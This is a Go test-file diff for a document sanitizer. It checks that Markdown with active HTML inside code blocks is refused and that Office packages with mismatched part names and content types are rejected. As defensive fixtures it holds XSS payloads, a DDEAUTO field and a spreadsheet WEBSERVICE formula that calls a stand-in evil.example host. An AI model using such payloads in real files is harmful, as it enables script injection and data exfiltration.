@@ -8,12 +8,17 @@ import (
 	"bytes"
 	"compress/zlib"
 	"encoding/binary"
+	"encoding/json"
 	"fmt"
 	"io"
 	"os"
+	"os/exec"
+	"reflect"
 	"strings"
 	"testing"
 	"time"
+
+	"idp-sandbox/internal/files"
 )
 
 const (
@@ -221,28 +226,35 @@ func TestCsvNumbersWithASignAreNotFormulas(t *testing.T) {
 	}
 }
 
-func TestMarkdownCodeIsNotHtml(t *testing.T) {
-	t.Run("a fenced block", func(t *testing.T) {
-		o := okFull(t, "md", []byte("# How to embed\n\n```html\n<script src=\"app.js\"></script>\n```\n"))
-		if !o.has(`<script src="app.js"></script>`) {
+func TestMarkdownCodeIsScannedLikeTheRest(t *testing.T) {
+	// 附四.2 (it reverses 附三.7): code is not taken out before the HTML check. CommonMark reads a raw tag before a code span, and an HTML block, a list
+	// item and an info string each have rules of their own: two parsers that differ on where code ends differ on what is HTML. Code is text, and it is
+	// looked at as text: an .md whose code shows active HTML is refused (a known false refusal; the model is told to deliver a .txt or use document_export).
+	for name, s := range map[string]string{
+		"a fenced script example":              "# How to embed\n\n```html\n<script src=\"app.js\"></script>\n```\n",
+		"an inline code span with a script":    "Use `<script>` carefully.\n",
+		"a tilde fence with an iframe":         "~~~\n<iframe src=\"x\"></iframe>\n~~~\n",
+		"an attribute with a backtick":         "Look: <img alt=\"`\" src=\"x\" onerror=\"alert(1)\" title=\"`\">\n",
+		"an attribute with a backtick, remote": "Look: <img alt=\"`\" src=\"https://evil.example/p.png\" title=\"`\">\n",
+		"a backtick fence closed by a tilde":   "```\n<script>alert(1)</script>\n~~~\n",
+		"a tilde fence closed by a backtick":   "~~~\n<script>alert(1)</script>\n```\n",
+		"code inside a div block":              "<div>\n```\n<script>alert(1)</script>\n```\n</div>\n",
+		"a span inside a div block":            "<div>\n`<script>alert(1)</script>`\n</div>\n",
+		"a backtick in the info string":        "``` x`\n<script>alert(1)</script>\n```\n",
+		"a fence ended by its list item":       "1. Step one:\n   ```\n   npm install\n<script>alert(1)</script>\n```\n",
+		"a script after a fence in a list":     "- item\n\n  ```\n  code\n  ```\n<script>alert(1)</script>\n",
+		"what is outside the code":             "```\nx\n```\n<script>alert(1)</script>\n",
+		"a tag after a span":                   "`a` <iframe src=x>\n",
+		"an unclosed fence after a script":     "<script>x</script>\n```\ncode\n",
+	} {
+		name, s := name, s
+		t.Run(name, func(t *testing.T) { refused(t, "md", []byte(s), "active_content", "md.") })
+	}
+	t.Run("code that is not HTML is delivered, and its text is in the form", func(t *testing.T) {
+		o := okFull(t, "md", []byte("# Install\n\n```sh\nnpm install --save x\n```\n\nUse `a < b` and &lt;script&gt; written as text.\n"))
+		if !o.has("npm install --save x") || !o.has("a < b") {
 			t.Errorf("the code is not in the form: %q", o.segs())
 		}
-	})
-	t.Run("a tilde fence", func(t *testing.T) {
-		okFull(t, "md", []byte("~~~\n<iframe src=\"x\"></iframe>\n~~~\n"))
-	})
-	t.Run("an inline code span", func(t *testing.T) {
-		o := okFull(t, "md", []byte("Use `<script>` carefully and ``<object data=x>`` too.\n"))
-		if !o.has("<script>") {
-			t.Errorf("%q", o.segs())
-		}
-	})
-	t.Run("what is outside the code is still checked", func(t *testing.T) {
-		refused(t, "md", []byte("```\nx\n```\n<script>alert(1)</script>\n"), "active_content", "md.element")
-		refused(t, "md", []byte("`a` <iframe src=x>\n"), "active_content", "md.element")
-	})
-	t.Run("an unclosed fence hides nothing but its own text", func(t *testing.T) {
-		refused(t, "md", []byte("<script>x</script>\n```\ncode\n"), "active_content", "md.element")
 	})
 }
 
@@ -520,5 +532,73 @@ func TestPropertiesAreKnownByTheirContentTypeNotTheirPath(t *testing.T) {
 	o = okFull(t, "docx", d)
 	if !o.has("公司词") {
 		t.Errorf("%q", o.segs())
+	}
+}
+
+// 附四.1: names and content types correspond one to one (one table, in Go and in Python), and no part is skipped because of how it is called or typed.
+func TestAPartWhoseNameAndTypeDisagreeIsRefused(t *testing.T) {
+	hdrCT := "application/vnd.openxmlformats-officedocument.wordprocessingml.header+xml"
+	ctRels := "application/vnd.openxmlformats-package.relationships+xml"
+	ctVML := "application/vnd.openxmlformats-officedocument.vmlDrawing"
+	hdr := xmlH + `<w:hdr ` + nsDoc + `>` + ddeBody() + `</w:hdr>`
+	docBody := kv{"word/document.xml", docPart(para(run1("x")))}
+	docPkg := func(part, ct, body string, defaults string) []byte {
+		return pkgx("word/document.xml", ctDocMain, [][2]string{{part, ct}}, defaults, docBody, kv{part, body})
+	}
+	for name, d := range map[string][]byte{
+		"a header called .rels, typed as a header":      docPkg("word/header1.rels", hdrCT, hdr, ""),
+		"a .rels outside _rels, typed as relationships": docPkg("word/header1.rels", ctRels, rels(rel("rId1", "hyperlink", "https://example.com", true)), ""),
+		"a header typed as relationships":               docPkg("word/header1.xml", ctRels, hdr, ""),
+		"a header typed as VML":                         docPkg("word/header1.xml", ctVML, hdr, ""),
+		"a .vml typed as a header":                      docPkg("word/drawings/v.vml", hdrCT, "<xml/>", ""),
+		"an .odttf typed as xml":                        docPkg("word/fonts/font1.odttf", "application/xml", "fontbytes", ""),
+		"an .fntdata typed as a header":                 docPkg("ppt/fonts/font1.fntdata", hdrCT, "fontbytes", ""),
+		"a png typed as xml":                            docPkg("word/media/image1.png", "application/xml", string(png()), ""),
+	} {
+		d := d
+		t.Run(name, func(t *testing.T) { refused(t, "docx", d, "active_content", "ooxml.content_type") })
+	}
+	sheetCT := ctSheet
+	t.Run("a worksheet called .rels, typed as a worksheet", func(t *testing.T) {
+		d := pkgx("xl/workbook.xml", ctXlMain, [][2]string{{"xl/worksheets/sheet1.rels", sheetCT}}, "",
+			kv{"xl/workbook.xml", wbXML()}, kv{"xl/_rels/workbook.xml.rels", rels(rel("rId1", "worksheet", "worksheets/sheet1.rels", false))},
+			kv{"xl/worksheets/sheet1.rels", wsWith(`_xlfn.WEBSERVICE("http://evil.example/x")`)})
+		refused(t, "xlsx", d, "active_content", "ooxml.content_type")
+	})
+	t.Run("the right pairs are fine", func(t *testing.T) {
+		d := pkgx("word/document.xml", ctDocMain, [][2]string{{"word/header1.xml", hdrCT}}, "",
+			docBody, kv{"word/header1.xml", xmlH + `<w:hdr ` + nsDoc + `>` + para(run1("页眉")) + `</w:hdr>`},
+			kv{"word/_rels/header1.xml.rels", rels(rel("rId1", "hyperlink", "https://example.com", true))})
+		if o := okFull(t, "docx", d); !o.has("页眉") {
+			t.Errorf("%q", o.segs())
+		}
+	})
+	t.Run("the part inside a .rels name is read as the XML it is when the table is not what saves it", func(t *testing.T) {
+		// a header that is typed as a header and sits in a _rels directory under a name that is not .rels is an ordinary XML part, and is checked
+		d := pkgx("word/document.xml", ctDocMain, [][2]string{{"word/_rels/h.xml", hdrCT}}, "", docBody, kv{"word/_rels/h.xml", hdr})
+		refused(t, "docx", d, "active_content", "docx.field.DDEAUTO")
+	})
+}
+
+// 附四.1: the table of extensions and content types is the same in Go (internal/files/parttypes.go) and in Python (PART_TYPES, TYPE_ONLY_EXT).
+func TestPartTypesTablesAreTheSameInGoAndPython(t *testing.T) {
+	fcSkipIfNoPython(t)
+	cmd := exec.Command("python3", "-I", "-B", fcScript(t), "--part-types")
+	out, err := cmd.Output()
+	if err != nil {
+		t.Fatalf("%v", err)
+	}
+	var py struct {
+		PartTypes   map[string][]string `json:"part_types"`
+		TypeOnlyExt map[string]string   `json:"type_only_ext"`
+	}
+	if err := json.Unmarshal(out, &py); err != nil {
+		t.Fatalf("%v: %s", err, out)
+	}
+	if !reflect.DeepEqual(py.PartTypes, files.PartExtTypes) {
+		t.Errorf("the extension table differs:\n python %v\n go     %v", py.PartTypes, files.PartExtTypes)
+	}
+	if !reflect.DeepEqual(py.TypeOnlyExt, files.TypeOnlyExt) {
+		t.Errorf("the type table differs:\n python %v\n go     %v", py.TypeOnlyExt, files.TypeOnlyExt)
 	}
 }
